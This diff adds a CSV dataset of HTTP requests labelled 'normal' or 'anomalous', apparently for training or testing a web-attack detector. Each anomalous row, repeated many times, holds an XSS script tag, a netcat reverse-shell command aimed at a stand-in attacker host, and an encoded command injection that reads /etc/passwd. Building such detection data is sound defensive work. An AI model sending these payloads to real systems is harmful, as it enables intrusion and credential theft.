@@ -1,0 +1,67 @@
+Method,User-Agent,Pragma,Cache-Control,Accept,Accept-encoding,Accept-charset,language,host,cookie,content-type,connection,length,content,classification,URL
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test?x=1
+GET,curl/8.1.2,,,*/*,,,,localhost,,,close,0,,normal,/test2?y=2
+POST,<script>alert('xss')</script>,,,*/*,,,,localhost,,application/x-www-form-urlencoded,close,41,input=; nc -e /bin/sh attacker.com 4444 &,anomalous,/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass
